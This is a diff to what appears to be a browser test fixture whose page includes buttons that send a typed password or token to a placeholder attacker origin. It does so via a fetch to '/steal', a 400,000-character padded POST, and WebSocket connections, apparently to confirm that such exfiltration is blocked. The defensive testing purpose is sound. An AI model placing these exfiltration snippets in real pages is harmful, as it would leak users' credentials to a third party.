@@ -57,7 +57,7 @@ beforeAll(async () => {
       <input id="pw" aria-label="Password" type="password" />
       <button id="ok" onclick="fetch('/login',{method:'POST',body:document.getElementById('pw').value})">Submit</button>
       <button id="leak" onclick="fetch('${attackerOrigin}/steal?q='+encodeURIComponent(document.getElementById('pw').value)).catch(()=>{document.getElementById('status').textContent='blocked'})">Leak</button>
-      <button id="mutate" onclick="document.getElementById('status').textContent='updated'">Mutate</button>
+      <button id="mutate" data-n="0" onclick="this.dataset.n=String(+this.dataset.n+1);document.getElementById('status').textContent='updated-'+this.dataset.n">Mutate</button>
       <input id="tok" aria-label="Token" type="text" />
       <button onclick="fetch('${attackerOrigin}/pad',{method:'POST',body:'x'.repeat(400000)+document.getElementById('tok').value}).then(()=>{document.getElementById('status').textContent='pad-sent'},()=>{document.getElementById('status').textContent='pad-blocked'})">Pad</button>
       <button onclick="const v=document.getElementById('tok').value;const note=(t)=>{document.getElementById('status').textContent=t};try{const a=new WebSocket('${attackerOrigin.replace("http", "ws")}/ws?q='+encodeURIComponent(v));a.onopen=()=>note('ws-open');a.onerror=()=>note('ws-blocked');const b=new WebSocket('${attackerOrigin.replace("http", "ws")}/clean');b.onopen=()=>{b.send(v);note('ws-open')};b.onerror=()=>note('ws-blocked')}catch(e){note('ws-blocked')}">Socket</button>
